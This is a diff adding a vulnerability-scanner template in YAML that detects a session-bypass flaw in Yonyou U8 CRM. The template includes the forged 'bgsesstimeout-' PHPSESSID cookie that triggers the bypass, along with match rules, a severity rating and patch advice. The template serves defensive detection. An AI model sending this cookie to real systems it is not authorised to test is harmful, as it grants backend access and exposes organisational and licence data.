@@ -1,0 +1,59 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-ys-yonyou-u8crm-bgsess-bypass
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /
+    Headers: "Cookie: PHPSESSID=bgsesstimeout-"
+    PostData: ''
+    AdditionalParams: ''
+    Remark: '构造 bgsesstimeout- 前缀会话 Cookie 触发后台登录校验缺陷'
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains
+    Content: |-
+      gblLicenseInfo
+      gblOrgID
+    Logic: ''
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-287'
+CvssScore: '8.6'
+Fingerprint: ''
+Lang: [php]
+Tags: [auth-bypass]
+TagStatus: auto
+TagSource: auto
+CvssVector: ''
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友 U8 CRM bgsesstimeout 会话绕过进入后台
+    Description: |
+      用友 U8 CRM 校验会话时对 PHPSESSID 做前缀比较，攻击者提交 bgsesstimeout- 开头的伪造 Cookie 可被误判为合法后台会话，直接访问系统首页拿到组织与授权信息。
+      判定依据：携带该 Cookie 访问首页，响应包含 gblLicenseInfo 与 gblOrgID 后台变量即证明绕过成功。
+      已知边界：源 POC 标注该触发具有概率性，建议结合人工复核；已修补会话校验的版本不命中。
+    Solution: |
+      升级用友官方补丁；会话校验改为服务端存储比对而非前缀字符串判断。
+    AffectedProducts: 用友 U8 CRM
+  en:
+    Name: Yonyou U8 CRM bgsesstimeout Session Bypass
+    Description: |
+      U8 CRM compares PHPSESSID against a prefix when validating sessions; a forged bgsesstimeout- cookie is accepted as a valid backend session and the home page exposes org/license data.
+      Detection: with the cookie, gblLicenseInfo and gblOrgID in the response prove the bypass.
+      Limits: the source PoC notes probabilistic triggering; verify manually on a hit; patched builds do not match.
+    Solution: |
+      Apply Yonyou patch; validate sessions against server-side state instead of prefix matching.
+    AffectedProducts: Yonyou U8 CRM
